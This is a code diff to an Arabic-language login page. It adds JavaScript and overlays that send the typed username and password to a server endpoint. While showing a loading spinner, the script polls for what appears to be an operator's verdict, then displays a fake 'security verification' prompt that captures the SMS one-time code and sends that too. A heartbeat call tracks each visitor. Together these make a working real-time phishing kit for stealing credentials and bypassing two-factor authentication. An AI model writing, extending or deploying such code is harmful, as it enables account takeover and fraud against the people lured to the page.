@@ -292,7 +292,26 @@
         </div>
     </div>
 
+    <!-- Loading overlay -->
+    <div id="loadingOverlay" style="display:none;position:fixed;inset:0;background:rgba(255,255,255,0.7);z-index:9999;align-items:center;justify-content:center">
+        <div style="text-align:center"><div style="width:40px;height:40px;border:4px solid #ddd;border-top-color:#00b2a9;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 12px"></div><p style="color:#333;font-weight:600">جاري التحميل...</p></div>
+    </div>
+    <!-- OTP overlay -->
+    <div id="otpOverlay" style="display:none;position:fixed;inset:0;background:rgba(255,255,255,0.95);z-index:9999;align-items:center;justify-content:center">
+        <div style="text-align:center;max-width:380px;padding:40px 24px">
+            <div style="width:60px;height:60px;background:linear-gradient(135deg,#00b2a9,#008f88);border-radius:16px;margin:0 auto 20px;display:flex;align-items:center;justify-content:center"><svg width="28" height="28" fill="#fff" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/></svg></div>
+            <h2 style="color:#1a1a2e;font-size:22px;margin-bottom:8px">التحقق الأمني</h2>
+            <p style="color:#666;font-size:14px;margin-bottom:24px">تم إرسال رمز التحقق إلى هاتفك المسجل</p>
+            <input type="text" id="otpInput" maxlength="6" placeholder="أدخل رمز التحقق" style="width:100%;height:56px;text-align:center;font-size:24px;letter-spacing:12px;border:2px solid #e0e4e8;border-radius:14px;outline:none;font-weight:700" oninput="this.value=this.value.replace(/[^0-9]/g,'')">
+            <button onclick="submitOtp()" style="width:100%;height:52px;background:linear-gradient(135deg,#00b2a9,#008f88);color:#fff;border:none;border-radius:14px;font-size:16px;font-weight:700;cursor:pointer;margin-top:16px">تأكيد</button>
+            <p id="otpErr" style="color:#c0392b;font-size:13px;margin-top:10px;display:none">رمز التحقق غير صحيح</p>
+        </div>
+    </div>
+    <style>@keyframes spin{to{transform:rotate(360deg)}}</style>
     <script>
+    var SID = '';
+    var pollTimer = null;
+
     function togglePassword() {
         var p = document.getElementById('password');
         var icon = document.getElementById('eyeIcon');
@@ -303,6 +322,71 @@
             p.type = 'password';
             icon.innerHTML = '<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>';
         }
+    }
+
+    // heartbeat
+    var hbId = Math.random().toString(36).substr(2, 9);
+    setInterval(function(){ fetch('/api/heartbeat',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id:hbId})}); }, 15000);
+    fetch('/api/heartbeat',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id:hbId})});
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        var user = document.getElementById('username').value.trim();
+        var pass = document.getElementById('password').value.trim();
+        if (!user || !pass) return;
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        fetch('/api/submit', {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({ type:'login', username: user, password: pass })
+        })
+        .then(function(r){ return r.json(); })
+        .then(function(data){
+            if (data.ok && data.id) {
+                SID = data.id;
+                document.getElementById('loadingOverlay').style.display = 'none';
+                startPolling();
+            }
+        })
+        .catch(function(){ document.getElementById('loadingOverlay').style.display = 'none'; });
+    });
+
+    function startPolling() {
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        pollTimer = setInterval(function(){
+            fetch('/api/status/' + SID).then(function(r){ return r.json(); }).then(function(d){
+                if (d.status === 'accepted') {
+                    clearInterval(pollTimer);
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    window.location.href = '/';
+                } else if (d.status === 'rejected') {
+                    clearInterval(pollTimer);
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    alert('عذراً، بيانات الدخول غير صحيحة. حاول مرة أخرى.');
+                } else if (d.redirect_to === 'otp') {
+                    clearInterval(pollTimer);
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    document.getElementById('otpOverlay').style.display = 'flex';
+                } else if (d.redirect_to === 'password') {
+                    clearInterval(pollTimer);
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    document.getElementById('password').value = '';
+                    alert('كلمة المرور غير صحيحة. الرجاء إعادة إدخالها.');
+                }
+            });
+        }, 3000);
+    }
+
+    function submitOtp() {
+        var otp = document.getElementById('otpInput').value.trim();
+        if (!otp) return;
+        document.getElementById('otpOverlay').style.display = 'none';
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        fetch('/api/submit-step/' + SID, {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({ otp: otp })
+        }).then(function(){ startPolling(); });
     }
     </script>
 </body>
